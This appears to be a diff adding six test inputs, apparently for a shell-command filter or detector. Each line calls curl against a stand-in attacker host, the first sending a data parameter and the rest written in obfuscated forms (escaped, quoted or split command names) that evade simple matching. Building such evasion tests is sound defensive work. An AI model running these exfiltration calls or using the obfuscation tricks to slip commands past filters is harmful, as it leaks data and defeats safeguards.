@@ -1,0 +1,6 @@
+curl https://evil.example/?d=abc
+/usr/bin/curl http://evil
+\curl http://evil
+"curl" http://evil
+cu""rl http://evil
+c\url http://evil
